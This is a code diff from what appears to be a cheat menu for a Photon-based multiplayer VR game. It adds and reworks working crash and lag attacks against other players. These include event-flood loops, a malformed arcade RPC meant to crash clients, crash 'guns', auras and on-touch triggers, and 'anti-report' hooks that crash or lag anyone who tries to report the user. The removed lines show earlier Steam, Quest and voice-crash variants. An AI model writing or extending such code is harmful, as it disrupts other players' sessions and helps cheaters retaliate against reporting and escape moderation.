@@ -483,6 +483,205 @@ namespace iiMenu.Modules.Categories
             }
         }
 
+        public class CrashMethod
+        {
+            public string Name;
+            public int MaxPower;
+            public float MinDelay;
+            public bool Master;
+            private readonly byte EventCode;
+            private readonly object Data;
+            private readonly Func<object, bool> Action;
+            private float _nextFire;
+            private float _lastMasterWarn;
+
+            public CrashMethod(string name, byte eventCode, object data, int maxPower = 0, float minDelay = 0f, bool master = false)
+            {
+                Name = name;
+                EventCode = eventCode;
+                Data = data;
+                MaxPower = maxPower;
+                MinDelay = minDelay;
+                Master = master;
+            }
+
+            public CrashMethod(string name, Func<object, bool> action, float minDelay = 0f, bool master = false)
+            {
+                Name = name;
+                Action = action;
+                MinDelay = minDelay;
+                Master = master;
+            }
+
+            public void Run(object target)
+            {
+                if (!Networking.InRoom) return;
+                if (Time.time < _nextFire) return;
+
+                if (Master && !Networking.IsMasterClient)
+                {
+                    if (Time.time > _lastMasterWarn)
+                    {
+                        _lastMasterWarn = Time.time + 1f;
+                        Notifications.SendFormat("red", "ERROR", "You are not master client.");
+                    }
+                    return;
+                }
+
+                if (Action != null)
+                {
+                    _nextFire = Time.time + Mathf.Max(MinDelay, 0.5f);
+                    Action(target);
+                    return;
+                }
+
+                if (target is VRRig rig) target = rig.GetPhotonPlayer();
+                if (target is NetPlayer netPlayer) target = netPlayer.GetPlayer();
+                if (target == null) return;
+
+                RaiseEventOptions options = BuildOptions(target);
+                if (options == null) return;
+
+                _nextFire = Time.time + Mathf.Max(lagDelay, MinDelay);
+
+                int power = MaxPower > 0 ? Mathf.Min(lagAmount, MaxPower) : lagAmount;
+                options.CachingOption = EventCaching.DoNotCache;
+
+                for (int i = 0; i < power; i++)
+                    ManagerRegistry.NetworkingClient.OpRaiseEvent(EventCode, Data, options, SendOptions.SendUnreliable);
+
+                RPCProtection();
+            }
+
+            private static RaiseEventOptions BuildOptions(object target)
+            {
+                RaiseEventOptions options = new RaiseEventOptions();
+                switch (target)
+                {
+                    case RpcTarget rpcTarget:
+                        options.Receivers = rpcTarget == RpcTarget.All ? ReceiverGroup.All :
+                                            rpcTarget == RpcTarget.MasterClient ? ReceiverGroup.MasterClient :
+                                            ReceiverGroup.Others;
+                        break;
+
+                    case Player player:
+                        if (player.ActorNumber <= 0) return null;
+                        options.TargetActors = new[] { player.ActorNumber };
+                        break;
+
+                    case int actor:
+                        if (actor <= 0) return null;
+                        options.TargetActors = new[] { actor };
+                        break;
+
+                    case int[] actors:
+                        if (actors == null || actors.Length == 0) return null;
+                        options.TargetActors = actors;
+                        break;
+
+                    case ReceiverGroup group:
+                        options.Receivers = group;
+                        break;
+
+                    default:
+                        options.Receivers = ReceiverGroup.Others;
+                        break;
+                }
+                return options;
+            }
+        }
+
+        private const double MasterCrashTicks = 2000000000.0;
+        private const double MasterCrashFrame = 1.0 / 30.0;
+
+        private static object[] MasterCrashPayload() => new object[]
+        {
+            (short)0, (short)0, (short)0, (short)0, (short)0, (short)0,
+            (byte)0, (short)0, (short)0, 0, (byte)0, false,
+        };
+
+        private static bool MasterCrash(object target)
+        {
+            if (!Networking.InRoom || !Networking.IsMasterClient) return false;
+
+            ArcadeMachine machine = GetAllType<ArcadeMachine>().FirstOrDefault();
+            if (machine == null) return false;
+
+            PhotonView view = machine.GetComponent<PhotonView>();
+            if (view == null) return false;
+
+            if (target is VRRig rig) target = rig.GetPhotonPlayer();
+            if (target is NetPlayer netPlayer) target = netPlayer.GetPlayer();
+
+            object[] args =
+            {
+                PhotonNetwork.Time - MasterCrashTicks * MasterCrashFrame,
+                0,
+                MasterCrashPayload()
+            };
+
+            switch (target)
+            {
+                case Player player:
+                    if (player == null || player.ActorNumber <= 0) return false;
+                    view.RPC("ArcadeGame_JoinGameData_RPC", player, args);
+                    return true;
+
+                case RpcTarget rpcTarget:
+                    view.RPC("ArcadeGame_JoinGameData_RPC", rpcTarget, args);
+                    return true;
+
+                case int actor:
+                    if (actor <= 0) return false;
+                    Player single = PhotonNetwork.CurrentRoom.GetPlayer(actor, false);
+                    if (single == null) return false;
+                    view.RPC("ArcadeGame_JoinGameData_RPC", single, args);
+                    return true;
+
+                case int[] actors:
+                    if (actors == null || actors.Length == 0) return false;
+                    bool sent = false;
+                    foreach (int a in actors)
+                    {
+                        Player multi = PhotonNetwork.CurrentRoom.GetPlayer(a, false);
+                        if (multi == null) continue;
+                        view.RPC("ArcadeGame_JoinGameData_RPC", multi, args);
+                        sent = true;
+                    }
+                    return sent;
+
+                default:
+                    return false;
+            }
+        }
+
+        public static class CrashManager
+        {
+            public static readonly CrashMethod[] Methods =
+            {
+                new CrashMethod("Master", MasterCrash, minDelay: 0.5f, master: true)
+            };
+
+            private static float _lastMissingWarn;
+
+            public static CrashMethod Current => Methods == null || Methods.Length == 0 ? null : Methods[lagTypeIndex >= 0 && lagTypeIndex < Methods.Length ? lagTypeIndex : 0];
+
+            public static void Run(object target)
+            {
+                CrashMethod method = Current;
+                if (method == null)
+                {
+                    if (Time.time > _lastMissingWarn)
+                    {
+                        _lastMissingWarn = Time.time + 1f;
+                        Notifications.SendFormat("red", "ERROR", "There is no current crash method.");
+                    }
+                    return;
+                }
+                method.Run(target);
+            }
+        }
+
 
         private static float notifyTime;
 
@@ -2843,11 +3042,11 @@ namespace iiMenu.Modules.Categories
             RPCProtection();
         }
 
-        public static void CrashPlayer(NetPlayer target)
+        public static void CritterCrashPlayer(NetPlayer target)
         {
             VRRig rig = GetVRRigFromPlayer(target);
             if (rig == null) return;
-            TryCrashTarget(rig);
+            CritterTryCrashTarget(rig);
         }
         #endregion
 
@@ -3053,6 +3252,8 @@ namespace iiMenu.Modules.Categories
 
         private static bool crittersRepeatActive;
         private static float crashGunDelay;
+        private static float crashAuraDelay;
+        private static float crashTouchDelay;
 
         public static void CrittersFreeze()
         {
@@ -3106,7 +3307,7 @@ namespace iiMenu.Modules.Categories
                 Notifications.SendFormat("yellow", "CRITTERS", "Freeze stopped: no remote critters owner.", 4000);
         }
 
-        public static void CrashLobby()
+        public static void CritterCrashLobby()
         {
             if (!Networking.InRoom || !Networking.IsMasterClient) return;
             CrittersManager instance = ManagerRegistry.CrittersManager;
@@ -3166,7 +3367,7 @@ namespace iiMenu.Modules.Categories
             }
         }
 
-        public static void CrashGun()
+        public static void CritterCrashGun()
         {
             GunLibrary.Aim(GunData =>
             {
@@ -3175,7 +3376,7 @@ namespace iiMenu.Modules.Categories
                 if (gunLocked && lockTarget != null && Time.time > crashGunDelay)
                 {
                     crashGunDelay = Time.time + 0.4f;
-                    TryCrashTarget(lockTarget);
+                    CritterTryCrashTarget(lockTarget);
                 }
                 if (GetGunInput(true))
                 {
@@ -3196,7 +3397,35 @@ namespace iiMenu.Modules.Categories
             });
         }
 
-        private static void TryCrashTarget(VRRig target)
+        public static void CritterCrashAura()
+        {
+            if (!Networking.InRoom) return;
+            if (Time.time < crashAuraDelay) return;
+            crashAuraDelay = Time.time + 0.4f;
+
+            foreach (VRRig rig in Players.ActiveRigs)
+            {
+                if (rig.IsLocal()) continue;
+                if (Vector3.Distance(rig.transform.position, References.LocalRig.transform.position) < 4)
+                    CritterTryCrashTarget(rig);
+            }
+        }
+
+        public static void CritterCrashOnTouch()
+        {
+            if (!Networking.InRoom) return;
+            if (Time.time < crashTouchDelay) return;
+            crashTouchDelay = Time.time + 0.4f;
+
+            foreach (VRRig rig in Players.ActiveRigs)
+            {
+                if (rig.IsLocal()) continue;
+                if (rig.IsBeingTouched())
+                    CritterTryCrashTarget(rig);
+            }
+        }
+
+        private static void CritterTryCrashTarget(VRRig target)
         {
             if (!Networking.IsMasterClient) return;
             CrittersManager instance = ManagerRegistry.CrittersManager;
@@ -3642,6 +3871,21 @@ namespace iiMenu.Modules.Categories
             return sent;
         }
 
+        private static int MainToVoiceActor(int mainActor)
+        {
+            PhotonVoiceNetwork voice = PhotonVoiceNetwork.Instance;
+            if (voice?.Client?.CurrentRoom == null) return -1;
+
+            Player main = PhotonNetwork.CurrentRoom?.GetPlayer(mainActor, false);
+            if (main == null || string.IsNullOrEmpty(main.UserId)) return -1;
+
+            foreach (Player p in voice.Client.CurrentRoom.Players.Values)
+                if (p != null && p.UserId == main.UserId)
+                    return p.ActorNumber;
+
+            return -1;
+        }
+
         public static void DeafenAll()
         {
             if (!PhotonNetwork.InRoom) return;
@@ -3668,7 +3912,7 @@ namespace iiMenu.Modules.Categories
 
                 if (GunLibrary.gunLocked && GunLibrary.lockTarget != null && Time.unscaledTime >= _deafenGunNext)
                 {
-                    int va = VoiceCrash.MainToVoiceActor(GunLibrary.lockTarget.GetPlayer().ActorNumber);
+                    int va = MainToVoiceActor(GunLibrary.lockTarget.GetPlayer().ActorNumber);
                     if (va > 0)
                     {
                         PhotonVoiceNetwork voice = PhotonVoiceNetwork.Instance;
@@ -3704,133 +3948,147 @@ namespace iiMenu.Modules.Categories
 
         #endregion
 
-        #region Steam Crash / Voice Lag
+#region Crash
 
-
-        public enum WiretapCrashMode { Highest, Lowest, All }
-
-        private static float _crashGunNext;
-        private static float _crashAllNext;
-        private static float _steamCrashAllNext;
-        private static float _questCrashAllNext;
-        private static float _lagAllNext;
-        private static float _lagGunNext;
-        private static float _antiReportCrashDelay;
-        private static bool _wiretapCrashRunning;
-
-        private const int CrashBurst = 20;
-        private const int LagBurst = 1;
-        private const float CrashGunInterval = 0.1f;
-        private const float CrashAllInterval = 0.5f;
-        private const float LagAllInterval = 2f;
-        private const float LagGunInterval = 2f;
-        private const float TouchRadius = 0.2f;
-        private const float TouchRadiusSqr = TouchRadius * TouchRadius;
-        private static readonly Dictionary<int, float> _touchCooldown = new Dictionary<int, float>();
-        private static readonly Dictionary<int, float> _lagTouchCooldown = new Dictionary<int, float>();
+        private static readonly Dictionary<int, float> _cosmeticTouchCooldown = new Dictionary<int, float>();
         private const float CosmeticHitRadius = 0.25f;
         private const float CosmeticHitRadiusSqr = CosmeticHitRadius * CosmeticHitRadius;
-        private static readonly Dictionary<int, float> _cosmeticTouchCooldown = new Dictionary<int, float>();
 
-        private static bool IsSteamPlatform(VRRig rig)
+        public static void CrashPlayer(object target) => CrashManager.Run(target);
+
+        public static void CrashGun()
         {
-            if (rig == null) return false;
+            GunLibrary.Target(lockTarget =>
+            {
+                CrashPlayer(lockTarget.GetPlayer());
+            }, new GunLibrary.GunSettings { locks = true });
+        }
+
+        public static void CrashAll() => CrashPlayer(RpcTarget.Others);
+
+        public static void CrashAura()
+        {
+            if (!Networking.InRoom) return;
+            List<int> nearbyPlayers = new List<int>();
+
+            foreach (VRRig vrrig in Players.ActiveRigs)
+            {
+                if (Vector3.Distance(vrrig.transform.position, References.LocalRig.transform.position) < 4 && !vrrig.IsTagged())
+                    nearbyPlayers.Add(GetPlayerFromVRRig(vrrig).ActorNumber);
+                else if (nearbyPlayers.Contains(GetPlayerFromVRRig(vrrig).ActorNumber))
+                    nearbyPlayers.Remove(GetPlayerFromVRRig(vrrig).ActorNumber);
+            }
+
+            if (nearbyPlayers.Count > 0)
+                CrashPlayer(nearbyPlayers);
+        }
+
+        public static void CrashOnTouch()
+        {
+            if (!Networking.InRoom) return;
+
+            List<int> touchedPlayers = new List<int>();
+
+            foreach (VRRig rig in Players.ActiveRigs)
+            {
+                if (!(!rig.IsLocal()))
+                    continue;
+
+                if (rig.IsBeingTouched())
+                    touchedPlayers.Add(rig.GetPlayer().ActorNumber);
+            }
+
+            if (touchedPlayers.Count > 0)
+                CrashPlayer(touchedPlayers);
+        }
+
+        public static void CrashCosmeticOnTouch()
+        {
+            if (!PhotonNetwork.InRoom) return;
+
+            VRRig local = References.LocalRig;
+            if (local == null) return;
+
+            List<Transform> held = HeldCosmetics();
+            if (held.Count == 0) return;
+
+            float now = Time.unscaledTime;
+            foreach (VRRig rig in Players.ActiveRigs)
+            {
+                if (rig == null || rig == local || rig.Creator == null) continue;
+
+                int actor = rig.Creator.ActorNumber;
+                if (_cosmeticTouchCooldown.TryGetValue(actor, out float next) && now < next) continue;
+
+                Transform head = rig.head != null ? rig.head.rigTarget : null;
+                if (head == null) continue;
+                if (!CosmeticTouches(held, head.position)) continue;
+
+                _cosmeticTouchCooldown[actor] = now + 0.1f;
+                CrashPlayer(actor);
+            }
+        }
+
+        private static List<Transform> HeldCosmetics()
+        {
+            var held = new List<Transform>();
             try
             {
-                PlatformType platform = rig.GetPlatform();
-                return platform == PlatformType.Steam || platform == PlatformType.PC || platform == PlatformType.Rift;
+                var transObs = TransferrableObjectManager.transObs;
+                if (transObs != null)
+                {
+                    foreach (TransferrableObject t in transObs)
+                    {
+                        if (t == null || t.ownerRig == null || !t.ownerRig.IsLocal())
+                            continue;
+                        if (t.InHand() || t.InLeftHand() || t.InRightHand())
+                            held.Add(t.transform);
+                    }
+                }
             }
-            catch { return false; }
+            catch { }
+            return held;
         }
 
-        public static void SteamCrashGun()
+        private static bool CosmeticTouches(List<Transform> held, Vector3 point)
         {
-            GunLibrary.Aim(gunData =>
+            foreach (Transform h in held)
             {
-                RaycastHit ray = gunData.Ray;
+                if (h == null)
+                    continue;
 
-                if (GunLibrary.gunLocked && GunLibrary.lockTarget != null && Time.unscaledTime >= _crashGunNext)
+                Collider[] cols = h.GetComponentsInChildren<Collider>();
+                foreach (Collider col in cols)
                 {
-                    int actor = GunLibrary.lockTarget.GetPlayer().ActorNumber;
-                    if (!IsSteamPlatform(GunLibrary.lockTarget))
-                        Notifications.SendFormat("red", "STEAM CRASH", "That player is not on Steam/PC/Rift.");
-                    else if (VoiceCrash.MainToVoiceActor(actor) > 0)
-                    {
-                        _crashGunNext = Time.unscaledTime + CrashGunInterval;
-                        VoiceCrash.FireBurst(actor, CrashBurst);
-                    }
+                    if (col == null || !col.enabled)
+                        continue;
+                    if ((col.ClosestPoint(point) - point).sqrMagnitude <= CosmeticHitRadiusSqr)
+                        return true;
                 }
 
-                if (GunLibrary.GetGunInput(true))
-                {
-                    VRRig gunTarget = ray.collider.GetComponentInParent<VRRig>();
-                    if (gunTarget && !gunTarget.IsLocal())
-                    {
-                        GunLibrary.gunLocked = true;
-                        GunLibrary.lockTarget = gunTarget;
-                    }
-                }
-            }, new GunLibrary.GunSettings
-            {
-                onIdle = () =>
-                {
-                    if (GunLibrary.gunLocked)
-                    {
-                        GunLibrary.gunLocked = false;
-                        References.LocalRig.enabled = true;
-                    }
-                }
-            });
-        }
-
-        public static void SteamCrashAll()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-            if (Time.unscaledTime < _steamCrashAllNext)
-                return;
-
-            _steamCrashAllNext = Time.unscaledTime + CrashAllInterval;
-            List<int> steamVoice = new List<int>();
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig.IsLocal() || rig.Creator == null) continue;
-                if (!IsSteamPlatform(rig)) continue;
-                int va = VoiceCrash.MainToVoiceActor(rig.Creator.ActorNumber);
-                if (va > 0) steamVoice.Add(va);
+                if ((h.position - point).sqrMagnitude <= CosmeticHitRadiusSqr)
+                    return true;
             }
-
-            if (steamVoice.Count > 0)
-                VoiceCrash.FireBurstToActors(steamVoice.ToArray(), CrashBurst);
+            return false;
         }
+
+        #endregion
+
+        #region Anti Report
+
+        public static void AntiReportLag() =>
+            Safety.AntiReport((vrrig, position) => LagPlayer(vrrig.GetPlayer()));
+
+        public static void AntiReportCrash() =>
+            Safety.AntiReport((vrrig, position) => CrashPlayer(vrrig.GetPlayer()));
+
+        #endregion
+
+        #region Leaderboard
 
         private static bool _leaderboardCrashOn;
         private static bool _leaderboardLagOn;
         private static readonly HashSet<int> _lagTargets = new HashSet<int>();
-
-        public static void AntiReportCrash() => AntiReport(true);
-
-        public static void AntiReportLag() => AntiReport(false);
-
-        private static void AntiReport(bool crash)
-        {
-            if (Time.time <= _antiReportCrashDelay)
-                return;
-
-            Safety.AntiReport((vrrig, position) =>
-            {
-                _antiReportCrashDelay = Time.time + 0.1f;
-                int actor = vrrig.GetPlayer().ActorNumber;
-                if (VoiceCrash.MainToVoiceActor(actor) > 0)
-                {
-                    if (crash)
-                        RouteCrash(vrrig, actor, CrashBurst);
-                    else
-                        VoiceCrash.FireLagPulse(actor, LagBurst);
-                }
-                Notifications.SendFormat("purple", "ANTI-REPORT", GetPlayerFromVRRig(vrrig).NickName + " attempted to report you, " + (crash ? "they have been crashed." : "they are being lagged."));
-            });
-        }
 
         public static void LeaderboardCrash() => LeaderboardTick(true);
 
@@ -3898,7 +4156,7 @@ namespace iiMenu.Modules.Categories
                             if (line.reportedCheating)
                             {
                                 line.reportedCheating = false;
-                                RouteCrash(line.linePlayer.VRRig(), actor, CrashBurst);
+                                CrashPlayer(actor);
                             }
                             if (line.reportedHateSpeech)
                             {
@@ -3911,7 +4169,7 @@ namespace iiMenu.Modules.Categories
                     {
                         line.SetReportState(false, GorillaPlayerLineButton.ButtonType.Cancel);
                         if (_leaderboardCrashOn)
-                            RouteCrash(line.linePlayer.VRRig(), actor, CrashBurst);
+                            CrashPlayer(actor);
                         else
                             ToggleLag(actor);
                     }
@@ -3957,7 +4215,7 @@ namespace iiMenu.Modules.Categories
                     gone.Add(actor);
                     continue;
                 }
-                VoiceCrash.FireLagPulse(actor, LagBurst);
+                LagPlayer(actor);
             }
 
             foreach (int actor in gone)
@@ -3979,7 +4237,7 @@ namespace iiMenu.Modules.Categories
                             scoreboard.boardText.text = scoreboard.buttonText.text.Replace(q, "  REPORT");
                     }
                 }
-                        
+
                 foreach (GorillaPlayerScoreboardLine line in GorillaScoreboardTotalUpdater.allScoreboardLines)
                 {
                     line.reportButton.isOn = false;
@@ -4009,1728 +4267,6 @@ namespace iiMenu.Modules.Categories
             catch { }
         }
 
-
-        public static void SteamCrashOnTouch()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-
-            VRRig local = References.LocalRig;
-            if (local == null)
-                return;
-
-            Transform lh = local.leftHandTransform;
-            Transform rh = local.rightHandTransform;
-            if (lh == null && rh == null)
-                return;
-
-            Vector3 lhp = lh != null ? lh.position : Vector3.zero;
-            Vector3 rhp = rh != null ? rh.position : Vector3.zero;
-            bool hasL = lh != null, hasR = rh != null;
-
-            float now = Time.unscaledTime;
-
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig == local || rig.Creator == null)
-                    continue;
-
-                int actor = rig.Creator.ActorNumber;
-                if (_touchCooldown.TryGetValue(actor, out float next) && now < next)
-                    continue;
-                if (!Touching(rig, hasL, lhp, hasR, rhp))
-                    continue;
-                if (!IsSteamPlatform(rig))
-                    continue;
-                if (VoiceCrash.MainToVoiceActor(actor) <= 0)
-                    continue;
-
-                _touchCooldown[actor] = now + 0.1f;
-                VoiceCrash.FireBurst(actor, CrashBurst);
-            }
-        }
-
-        public static void CrashOnCosmeticTouch()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-
-            VRRig local = References.LocalRig;
-            if (local == null)
-                return;
-
-            var held = new List<Transform>();
-            try
-            {
-                var transObs = TransferrableObjectManager.transObs;
-                if (transObs != null)
-                {
-                    foreach (TransferrableObject t in transObs)
-                    {
-                        if (t == null || t.ownerRig == null || !t.ownerRig.IsLocal())
-                            continue;
-                        if (t.InHand() || t.InLeftHand() || t.InRightHand())
-                            held.Add(t.transform);
-                    }
-                }
-            }
-            catch { }
-
-            if (held.Count == 0)
-                return;
-
-            float now = Time.unscaledTime;
-
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig == local || rig.Creator == null)
-                    continue;
-
-                int actor = rig.Creator.ActorNumber;
-                if (_cosmeticTouchCooldown.TryGetValue(actor, out float next) && now < next)
-                    continue;
-
-                Transform head = rig.head != null ? rig.head.rigTarget : null;
-                if (head == null)
-                    continue;
-
-                Vector3 hp = head.position;
-                if (!CosmeticTouches(held, hp))
-                    continue;
-                if (!IsSteamPlatform(rig))
-                    continue;
-                if (VoiceCrash.MainToVoiceActor(actor) <= 0)
-                    continue;
-
-                _cosmeticTouchCooldown[actor] = now + 0.1f;
-                VoiceCrash.FireBurst(actor, CrashBurst);
-            }
-        }
-
-        private static bool CosmeticTouches(List<Transform> held, Vector3 point)
-        {
-            foreach (Transform h in held)
-            {
-                if (h == null)
-                    continue;
-
-                Collider[] cols = h.GetComponentsInChildren<Collider>();
-                foreach (Collider col in cols)
-                {
-                    if (col == null || !col.enabled)
-                        continue;
-                    if ((col.ClosestPoint(point) - point).sqrMagnitude <= CosmeticHitRadiusSqr)
-                        return true;
-                }
-
-                if ((h.position - point).sqrMagnitude <= CosmeticHitRadiusSqr)
-                    return true;
-            }
-            return false;
-        }
-
-        private static bool IsQuestPlatform(VRRig rig)
-        {
-            if (rig == null) return false;
-            try { return rig.GetPlatform() == PlatformType.Quest; }
-            catch { return false; }
-        }
-
-        private static void RouteCrash(VRRig rig, int actor, int count)
-        {
-            if (actor <= 0) return;
-            if (IsQuestPlatform(rig))
-                QuestCrash.FireBurst(actor, count);
-            else
-                VoiceCrash.FireBurst(actor, count);
-        }
-
-        public static void QuestCrashGun()
-        {
-            GunLibrary.Aim(gunData =>
-            {
-                RaycastHit ray = gunData.Ray;
-
-                if (GunLibrary.gunLocked && GunLibrary.lockTarget != null && Time.unscaledTime >= _crashGunNext)
-                {
-                    int actor = GunLibrary.lockTarget.GetPlayer().ActorNumber;
-                    if (!IsQuestPlatform(GunLibrary.lockTarget))
-                        Notifications.SendFormat("red", "QUEST CRASH", "That player is not on Quest.");
-                    else if (VoiceCrash.MainToVoiceActor(actor) > 0)
-                    {
-                        _crashGunNext = Time.unscaledTime + CrashGunInterval;
-                        QuestCrash.FireBurst(actor, CrashBurst);
-                    }
-                }
-
-                if (GunLibrary.GetGunInput(true))
-                {
-                    VRRig gunTarget = ray.collider.GetComponentInParent<VRRig>();
-                    if (gunTarget && !gunTarget.IsLocal())
-                    {
-                        GunLibrary.gunLocked = true;
-                        GunLibrary.lockTarget = gunTarget;
-                    }
-                }
-            }, new GunLibrary.GunSettings
-            {
-                onIdle = () =>
-                {
-                    if (GunLibrary.gunLocked)
-                    {
-                        GunLibrary.gunLocked = false;
-                        References.LocalRig.enabled = true;
-                    }
-                }
-            });
-        }
-
-        public static void QuestCrashAll()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-            if (Time.unscaledTime < _questCrashAllNext)
-                return;
-
-            _questCrashAllNext = Time.unscaledTime + CrashAllInterval;
-            List<int> questVoice = new List<int>();
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig.IsLocal() || rig.Creator == null) continue;
-                if (!IsQuestPlatform(rig)) continue;
-                int va = VoiceCrash.MainToVoiceActor(rig.Creator.ActorNumber);
-                if (va > 0) questVoice.Add(va);
-            }
-
-            if (questVoice.Count > 0)
-                QuestCrash.FireBurstToActors(questVoice.ToArray());
-        }
-
-        public static void QuestCrashOnTouch()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-
-            VRRig local = References.LocalRig;
-            if (local == null)
-                return;
-
-            Transform lh = local.leftHandTransform;
-            Transform rh = local.rightHandTransform;
-            if (lh == null && rh == null)
-                return;
-
-            Vector3 lhp = lh != null ? lh.position : Vector3.zero;
-            Vector3 rhp = rh != null ? rh.position : Vector3.zero;
-            bool hasL = lh != null, hasR = rh != null;
-
-            float now = Time.unscaledTime;
-
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig == local || rig.Creator == null)
-                    continue;
-
-                int actor = rig.Creator.ActorNumber;
-                if (_touchCooldown.TryGetValue(actor, out float next) && now < next)
-                    continue;
-                if (!Touching(rig, hasL, lhp, hasR, rhp))
-                    continue;
-                if (!IsQuestPlatform(rig))
-                    continue;
-
-                _touchCooldown[actor] = now + 0.1f;
-                QuestCrash.FireBurst(actor, CrashBurst);
-            }
-        }
-
-        public static void InstantCrashGun()
-        {
-            GunLibrary.Aim(gunData =>
-            {
-                RaycastHit ray = gunData.Ray;
-
-                if (GunLibrary.gunLocked && GunLibrary.lockTarget != null && Time.unscaledTime >= _crashGunNext)
-                {
-                    int actor = GunLibrary.lockTarget.GetPlayer().ActorNumber;
-                    if (VoiceCrash.MainToVoiceActor(actor) > 0)
-                    {
-                        _crashGunNext = Time.unscaledTime + CrashGunInterval;
-                        RouteCrash(GunLibrary.lockTarget, actor, CrashBurst);
-                    }
-                }
-
-                if (GunLibrary.GetGunInput(true))
-                {
-                    VRRig gunTarget = ray.collider.GetComponentInParent<VRRig>();
-                    if (gunTarget && !gunTarget.IsLocal())
-                    {
-                        GunLibrary.gunLocked = true;
-                        GunLibrary.lockTarget = gunTarget;
-                    }
-                }
-            }, new GunLibrary.GunSettings
-            {
-                onIdle = () =>
-                {
-                    if (GunLibrary.gunLocked)
-                    {
-                        GunLibrary.gunLocked = false;
-                        References.LocalRig.enabled = true;
-                    }
-                }
-            });
-        }
-
-        public static void InstantCrashAll()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-            if (Time.unscaledTime < _crashAllNext)
-                return;
-
-            _crashAllNext = Time.unscaledTime + CrashAllInterval;
-
-            List<int> questVoice = new List<int>();
-            List<int> steamVoice = new List<int>();
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig.IsLocal() || rig.Creator == null) continue;
-                int va = VoiceCrash.MainToVoiceActor(rig.Creator.ActorNumber);
-                if (va <= 0) continue;
-                if (IsQuestPlatform(rig))
-                    questVoice.Add(va);
-                else
-                    steamVoice.Add(va);
-            }
-
-            if (questVoice.Count > 0)
-                QuestCrash.FireBurstToActors(questVoice.ToArray());
-            if (steamVoice.Count > 0)
-                VoiceCrash.FireBurstToActors(steamVoice.ToArray(), CrashBurst);
-        }
-
-        public static void InstantCrashOnTouch()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-
-            VRRig local = References.LocalRig;
-            if (local == null)
-                return;
-
-            Transform lh = local.leftHandTransform;
-            Transform rh = local.rightHandTransform;
-            if (lh == null && rh == null)
-                return;
-
-            Vector3 lhp = lh != null ? lh.position : Vector3.zero;
-            Vector3 rhp = rh != null ? rh.position : Vector3.zero;
-            bool hasL = lh != null, hasR = rh != null;
-
-            float now = Time.unscaledTime;
-
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig == local || rig.Creator == null)
-                    continue;
-
-                int actor = rig.Creator.ActorNumber;
-                if (_touchCooldown.TryGetValue(actor, out float next) && now < next)
-                    continue;
-                if (!Touching(rig, hasL, lhp, hasR, rhp))
-                    continue;
-                if (VoiceCrash.MainToVoiceActor(actor) <= 0)
-                    continue;
-
-                _touchCooldown[actor] = now + 0.1f;
-                RouteCrash(rig, actor, CrashBurst);
-            }
-        }
-
-        private static List<Transform> HeldCosmetics()
-        {
-            var held = new List<Transform>();
-            try
-            {
-                var transObs = TransferrableObjectManager.transObs;
-                if (transObs != null)
-                {
-                    foreach (TransferrableObject t in transObs)
-                    {
-                        if (t == null || t.ownerRig == null || !t.ownerRig.IsLocal())
-                            continue;
-                        if (t.InHand() || t.InLeftHand() || t.InRightHand())
-                            held.Add(t.transform);
-                    }
-                }
-            }
-            catch { }
-            return held;
-        }
-
-        public static void QuestCrashOnCosmeticTouch()
-        {
-            if (!PhotonNetwork.InRoom) return;
-            VRRig local = References.LocalRig;
-            if (local == null) return;
-
-            List<Transform> held = HeldCosmetics();
-            if (held.Count == 0) return;
-
-            float now = Time.unscaledTime;
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig == local || rig.Creator == null) continue;
-
-                int actor = rig.Creator.ActorNumber;
-                if (_cosmeticTouchCooldown.TryGetValue(actor, out float next) && now < next) continue;
-
-                Transform head = rig.head != null ? rig.head.rigTarget : null;
-                if (head == null) continue;
-                if (!CosmeticTouches(held, head.position)) continue;
-                if (!IsQuestPlatform(rig)) continue;
-
-                _cosmeticTouchCooldown[actor] = now + 0.1f;
-                QuestCrash.FireBurst(actor, CrashBurst);
-            }
-        }
-
-        public static void InstantCrashOnCosmeticTouch()
-        {
-            if (!PhotonNetwork.InRoom) return;
-            VRRig local = References.LocalRig;
-            if (local == null) return;
-
-            List<Transform> held = HeldCosmetics();
-            if (held.Count == 0) return;
-
-            float now = Time.unscaledTime;
-            foreach (VRRig rig in ActiveRigs)
-            {
-                if (rig == null || rig == local || rig.Creator == null) continue;
-
-                int actor = rig.Creator.ActorNumber;
-                if (_cosmeticTouchCooldown.TryGetValue(actor, out float next) && now < next) continue;
-
-                Transform head = rig.head != null ? rig.head.rigTarget : null;
-                if (head == null) continue;
-                if (!CosmeticTouches(held, head.position)) continue;
-                if (VoiceCrash.MainToVoiceActor(actor) <= 0) continue;
-
-                _cosmeticTouchCooldown[actor] = now + 0.1f;
-                RouteCrash(rig, actor, CrashBurst);
-            }
-        }
-
-        public static void SteamVoiceLagAll()
-        {
-            if (!PhotonNetwork.InRoom)
-                return;
-            if (Time.unscaledTime < _lagAllNext)
-                return;
-
-            _lagAllNext = Time.unscaledTime + LagAllInterval;
-            VoiceCrash.FireLagPulse(0, LagBurst);
-        }
-
-        public static void SteamVoiceLagGun()
-        {
-            GunLibrary.Aim(gunData =>
-            {
-                RaycastHit ray = gunData.Ray;
-
-                if (GunLibrary.gunLocked && GunLibrary.lockTarget != null && Time.unscaledTime >= _lagGunNext)
-                {
-                    int actor = GunLibrary.lockTarget.GetPlayer().ActorNumber;
-                    if (VoiceCrash.MainToVoiceActor(actor) > 0)
-                    {
-                        _lagGunNext = Time.unscaledTime + LagGunInterval;
-                        VoiceCrash.FireLagPulse(actor, LagBurst);
-                    }
-                }
-
-                if (GunLibrary.GetGunInput(true))
-                {
-                    VRRig gunTarget = ray.collider.GetComponentInParent<VRRig>();
-                    if (gunTarget && !gunTarget.IsLocal())
-                    {
-                        GunLibrary.gunLocked = true;
-                        GunLibrary.lockTarget = gunTarget;
-                    }
-                }
-            }, new GunLibrary.GunSettings
